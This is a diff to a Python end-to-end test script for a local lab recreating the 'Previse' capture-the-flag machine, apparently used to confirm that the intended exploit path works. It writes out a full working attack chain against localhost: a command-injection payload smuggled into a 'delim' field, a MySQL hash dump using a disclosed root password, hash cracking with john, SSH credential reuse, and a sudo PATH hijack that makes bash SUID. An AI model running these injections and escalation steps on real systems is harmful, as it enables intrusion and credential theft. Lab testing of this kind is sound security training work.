@@ -11,7 +11,6 @@ from pathlib import Path
 import paramiko
 import requests
 
-ROOT = Path(__file__).resolve().parents[3]
 LAB = Path(__file__).resolve().parents[1]
 BASE = "http://127.0.0.1:18080"
 SSH_PORT = 12222
@@ -37,9 +36,20 @@ def wait_for_http():
 def main():
     wait_for_http()
 
+    # A normal failed login must remain a failed login.
+    invalid = requests.post(
+        BASE + "/login.php",
+        data={"username": "not-a-user", "password": "incorrect"},
+        allow_redirects=False,
+        timeout=10,
+    )
+    assert invalid.status_code == 200
+    assert "Invalid Username or Password" in invalid.text
+
     # Execute After Redirect: inspect the original 302 response and its body.
     unauth = requests.get(BASE + "/accounts.php", allow_redirects=False, timeout=10)
     assert unauth.status_code == 302
+    assert unauth.headers.get("Location", "").endswith("login.php")
     assert "Add New Account" in unauth.text
 
     # The same missing termination lets an unauthenticated POST create an account.
@@ -61,10 +71,12 @@ def main():
     )
     assert login.status_code == 302
     assert session.cookies.get("PHPSESSID")
+
     status_page = session.get(BASE + "/status.php", timeout=10)
     assert status_page.status_code == 200 and "Website Status" in status_page.text
     log_page = session.get(BASE + "/file_logs.php", timeout=10)
     assert log_page.status_code == 200 and "Request Log Data" in log_page.text
+    assert all(value in log_page.text for value in ('value="comma"', 'value="space"', 'value="tab"'))
 
     # Ordinary upload is database-backed and is not executable from the webroot.
     upload = session.post(
@@ -72,11 +84,12 @@ def main():
         files={"userData": ("proof.php", b"<?php echo 'UPLOAD_EXECUTED'; ?>", "application/x-php")},
         timeout=15,
     )
-    assert upload.status_code == 200
+    assert upload.status_code == 200 and "File successfully uploaded" in upload.text
     page = session.get(BASE + "/files.php", timeout=10).text
     match = re.search(r'href="download.php\?file=(\d+)">proof\.php</a>', page)
     assert match, "uploaded database file is not listed"
     downloaded = session.get(BASE + "/download.php", params={"file": match.group(1)}, timeout=10)
+    assert downloaded.status_code == 200
     assert downloaded.content == b"<?php echo 'UPLOAD_EXECUTED'; ?>"
     not_executable = requests.get(BASE + "/proof.php", timeout=10)
     assert not_executable.status_code == 404
@@ -100,16 +113,23 @@ def main():
     normal_export = session.post(BASE + "/logs.php", data={"delim": "comma"}, timeout=15)
     assert normal_export.status_code == 200 and b"ttpwebtest" in normal_export.content
 
-    # Real PHP exec() command injection executes as www-data.
-    payload = "comma; id > /var/www/html/rce-proof.txt"
-    session.post(BASE + "/logs.php", data={"delim": payload}, timeout=15)
-    proof = session.get(BASE + "/rce-proof.txt", timeout=10)
-    assert proof.status_code == 200 and "uid=33(www-data)" in proof.text
+    # Real PHP exec() command injection executes as www-data. Use the actual
+    # writable log-output path; the webroot itself is deliberately root-owned.
+    rce_response = session.post(
+        BASE + "/logs.php",
+        data={"delim": "comma; id > /var/www/out.log"},
+        timeout=15,
+    )
+    assert rce_response.status_code == 200
+    assert b"uid=33(www-data)" in rce_response.content
 
     # Use the disclosed MySQL credential through the same command-injection boundary.
-    query = "comma; mysql -uroot -p" + DB_PASSWORD + " -N -e 'SELECT password FROM previse.accounts WHERE username=\"m4lwhere\"' > /var/www/html/hash-proof.txt"
-    session.post(BASE + "/logs.php", data={"delim": query}, timeout=15)
-    hash_response = session.get(BASE + "/hash-proof.txt", timeout=10)
+    query = (
+        "comma; mysql -uroot -p" + DB_PASSWORD
+        + " -N -e 'SELECT password FROM previse.accounts "
+        + "WHERE username=\"m4lwhere\"' > /var/www/out.log"
+    )
+    hash_response = session.post(BASE + "/logs.php", data={"delim": query}, timeout=15)
     assert hash_response.status_code == 200
     password_hash = hash_response.text.strip()
     assert password_hash.startswith("$1$") and "🧂" in password_hash
@@ -120,14 +140,28 @@ def main():
         pot_file = Path(temp) / "john.pot"
         hash_file.write_text("m4lwhere:" + password_hash + "\n")
         subprocess.run(
-            ["john", "--format=md5crypt", "--encoding=UTF-8", "--wordlist=" + str(LAB / "tests/wordlist.txt"), "--pot=" + str(pot_file), str(hash_file)],
+            [
+                "john",
+                "--format=md5crypt",
+                "--encoding=UTF-8",
+                "--wordlist=" + str(LAB / "tests/wordlist.txt"),
+                "--pot=" + str(pot_file),
+                str(hash_file),
+            ],
             check=False,
             stdout=subprocess.PIPE,
             stderr=subprocess.STDOUT,
             text=True,
         )
         show = subprocess.run(
-            ["john", "--show", "--format=md5crypt", "--encoding=UTF-8", "--pot=" + str(pot_file), str(hash_file)],
+            [
+                "john",
+                "--show",
+                "--format=md5crypt",
+                "--encoding=UTF-8",
+                "--pot=" + str(pot_file),
+                str(hash_file),
+            ],
             check=True,
             stdout=subprocess.PIPE,
             stderr=subprocess.STDOUT,
@@ -135,10 +169,28 @@ def main():
         )
         assert "m4lwhere:" + TRAINING_PASSWORD in show.stdout, show.stdout
 
+    # End the Web session and prove that the protected log processor no longer accepts it.
+    logout = session.get(BASE + "/logout.php", allow_redirects=False, timeout=10)
+    assert logout.status_code == 302 and logout.headers.get("Location", "").endswith("login.php")
+    after_logout = session.post(
+        BASE + "/logs.php",
+        data={"delim": "comma"},
+        allow_redirects=False,
+        timeout=10,
+    )
+    assert after_logout.status_code == 302
+    assert after_logout.headers.get("Location", "").endswith("login.php")
+
     # SSH credential reuse retrieves the User Flag.
     ssh = paramiko.SSHClient()
     ssh.set_missing_host_key_policy(paramiko.AutoAddPolicy())
-    ssh.connect("127.0.0.1", port=SSH_PORT, username="m4lwhere", password=TRAINING_PASSWORD, timeout=10)
+    ssh.connect(
+        "127.0.0.1",
+        port=SSH_PORT,
+        username="m4lwhere",
+        password=TRAINING_PASSWORD,
+        timeout=10,
+    )
     _, stdout, stderr = ssh.exec_command("cat /home/m4lwhere/user.txt", timeout=10)
     user_flag = stdout.read().decode().strip()
     assert user_flag == USER_FLAG, stderr.read().decode()
@@ -149,7 +201,8 @@ def main():
         "printf '#!/bin/sh\\nchmod 4755 /bin/bash\\n' > /home/m4lwhere/pathbin/gzip && "
         "chmod 0755 /home/m4lwhere/pathbin/gzip && "
         "export PATH=/home/m4lwhere/pathbin:/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin && "
-        "printf '%s\\n' '" + TRAINING_PASSWORD + "' | sudo -S /opt/scripts/access_backup.sh >/tmp/backup.log 2>&1 && "
+        "printf '%s\\n' '" + TRAINING_PASSWORD + "' | "
+        "sudo -S /opt/scripts/access_backup.sh >/tmp/backup.log 2>&1 && "
         "/bin/bash -p -c 'cat /root/root.txt'"
     )
     _, stdout, stderr = ssh.exec_command(command, timeout=30)
@@ -158,7 +211,11 @@ def main():
     assert root_flag == ROOT_FLAG, error
     ssh.close()
 
-    print("Previse independent player E2E passed: Execute After Redirect -> source disclosure -> command injection -> MySQL hash -> SSH User -> sudo PATH Root.")
+    print(
+        "Previse independent player E2E passed: HTTP redirect/auth boundary -> "
+        "backup disclosure -> command injection -> MySQL hash recovery -> "
+        "SSH User -> sudo PATH Root."
+    )
 
 
 if __name__ == "__main__":
